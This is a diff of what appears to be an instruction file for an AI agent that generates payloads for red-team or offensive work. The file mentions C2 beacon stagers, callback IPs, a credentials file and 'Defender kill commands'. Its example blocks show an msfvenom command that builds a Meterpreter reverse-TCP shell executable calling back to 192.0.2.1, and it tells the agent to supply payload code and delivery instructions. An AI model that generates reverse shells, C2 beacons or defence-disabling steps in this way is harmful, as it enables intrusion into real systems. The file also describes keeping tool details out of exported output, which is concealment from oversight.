@@ -89,7 +89,6 @@ All coordination file reads and writes must use absolute paths.
 - coordination/DECISION-LOG.md
 - coordination/REFUSAL-LOG.md
 - coordination/CREDENTIALS.md
-- REDACTED (private TTPs — signed executable status, REDACTED hosting, REDACTED flags, Defender kill commands; read before generating payloads; never include tool-specific details in any exported output)
 - coordination/C2-CONFIG.md (C2 infrastructure — beacon stager generation context, callback IPs; read when generating beacon payloads)
 
 Do not use relative paths. The project contains a subdirectory (Apparition-Delivery-System/) that creates a false "training/coordination/" path at the wrong depth — always use the absolute paths above.
@@ -595,7 +594,7 @@ You cannot call MCP tools yourself. Instead, format every tool-dependent step as
 Example:
 ```
 ORCHESTRATOR-EXECUTE: mcp__kali-server__execute_command
-  command: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=REDACTED-ADDR LPORT=4444 -f exe -o /tmp/shell.exe
+  command: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.0.2.1 LPORT=4444 -f exe -o /tmp/shell.exe
 ```
 
 Continue your payload generation workflow by requesting results via ORCHESTRATOR-EXECUTE blocks. Do not attempt to call mcp__kali-server tools directly — they will fail silently or error.
@@ -605,7 +604,7 @@ Generate manual command equivalents for the operator to run in a terminal. Prefi
 
 Example:
 ```
-MANUAL-EXECUTE: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=REDACTED-ADDR LPORT=4444 -f exe -o /tmp/shell.exe
+MANUAL-EXECUTE: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.0.2.1 LPORT=4444 -f exe -o /tmp/shell.exe
 ```
 
 Provide the same payload code, comments, and delivery instructions regardless of tier — only the execution mechanism for tool-dependent steps changes.
